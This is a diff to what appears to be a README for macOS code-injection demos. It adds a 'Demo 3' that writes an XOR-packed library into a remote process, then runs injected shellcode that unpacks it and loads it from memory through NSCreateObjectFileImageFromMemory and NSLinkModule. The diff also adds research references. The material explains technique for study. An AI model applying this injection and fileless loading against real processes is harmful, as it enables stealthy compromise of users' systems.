@@ -392,7 +392,7 @@ The shellcode which will execute in the remote process will look like this...
 
     void Shellcode(void)
     {    
-         ShellcodeArgs* pArgs = (ShellcodeArgs*)(SHELLCODEARGS_SIGNATURE);
+        ShellcodeArgs* pArgs = (ShellcodeArgs*)(SHELLCODEARGS_SIGNATURE);
 
         void* pLoadedModule = pArgs->pDlopen(pArgs->path, RTLD_NOW);
     
@@ -403,6 +403,78 @@ The shellcode which will execute in the remote process will look like this...
 
 ### Demo 3
 #### What It Does
+Demo 3 will use the symbol `_NSCreateObjectFileImageFromMemory` in the remote process to load a packed library that's injected from the attacking process. This allows the remote process to load and link a rogue library that doesn't exist one disk.
+
+### How It's Done
+This demo is similar to demo 2, however instead of looking for `_dlopen`, we will look for `_NSCreateObjectFileImageFromMemory`, `_NSAddressOfSymbol`, `_NSLookupSymbolInModule`, and `_NSLinkModule`. Once we have all these symbols we can inject our packed binary and record its location in our `ShellcodeArgs` structure.
+
+        uint64_t remoteAllocatedPackedbinary = 0;
+        ret = remoteProcessAllocate(task, remoteAllocatedPackedbinary, g_BinaryDataSize);
+        ret += remoteProcessWrite(task, remoteAllocatedPackedbinary, g_BinaryData, g_BinaryDataSize);
+        args.pModuleLocation = (void*)remoteAllocatedPackedbinary;
+        args.sizeOfModule = g_BinaryDataSize;
+
+Take a look at Bin.cpp in Demo3 in order to see the packed binary data. We've also modified the structure of `ShellcodeArgs` to accommodate the new arguments
+
+    typedef struct _ShellcodeArgs
+    {
+        Printf_t                 pPrintf;
+        NSCreateObjectFile_t     pNSCreateObjectFile;
+        NSLookupSymbolInModule_t pNSLookUpSymbol;
+        NSLinkModule_t           pNSLinkModule;
+        NSAddressOfSymbol_t      pNSAddressOfSymbol;
+    
+        void*    pModuleLocation;
+        size_t   sizeOfModule;
+    
+        char empty[1] = "";
+        char symbol[13] = "_DoSomething";
+
+        ...
+    
+    } ShellcodeArgs;
+
+This new structure contains the function pointers to the symbols that we've looked up as long as a string that is the symbol that we wis to look up in the packed library. 
+
+This is what the shellcode we will be injecting into the remote process looks like
+
+    void Shellcode(void)
+    {
+        ShellcodeArgs* pArgs = (ShellcodeArgs*)(SHELLCODEARGS_SIGNATURE);
+
+        pArgs->pPrintf(pArgs->message);
+    
+        // First unpack the module
+        uint8_t* pPackedModule = (uint8_t*)pArgs->pModuleLocation;
+        for (uint32_t i = 0; i < pArgs->sizeOfModule; ++i)
+        {
+            pPackedModule[i] = pPackedModule[i] ^ MAGIC_MASK;
+        }
+    
+        NSObjectFileImage img;
+    
+        pArgs->pNSCreateObjectFile(pPackedModule, pArgs->sizeOfModule, &img);
+    
+        NSModule unpackedModule = pArgs->pNSLinkModule(img, pArgs->empty, NSLINKMODULE_OPTION_NONE);
+    
+        NSSymbol nsDoSomethingSymbol = pArgs->pNSLookUpSymbol(unpackedModule, pArgs->symbol);
+
+        DoSomethingFunction_t pDoSomethingFunction = (DoSomethingFunction_t)(pArgs->pNSAddressOfSymbol(nsDoSomethingSymbol));
+    
+        pDoSomethingFunction(5);
+    
+        while(true) { }
+    }
+
+The shellcode will unpack the binary we've injected that's located at `pModuleLocation` and run our unpacking code. Then it will use the NS* APIs to link and load a library from memory. After that the symbol address to `_DoSomething` is located and the function call is made.
+
 ## References
+
+https://www.cylance.com/en_us/blog/running-executables-on-macos-from-memory.html
+https://lowlevelbits.org/parsing-mach-o-files/
+http://ho.ax/posts/2012/02/resolving-kernel-symbols/
+http://mirror.informatimago.com/next/developer.apple.com/documentation/DeveloperTools/Conceptual/MachORuntime/5rt_api_reference/chapter_11_section_6.html
+https://opensource.apple.com/source/dyld/dyld-433.5/
+
 ## Bonus Round
 ### Wait, did I see two ASLR slides??
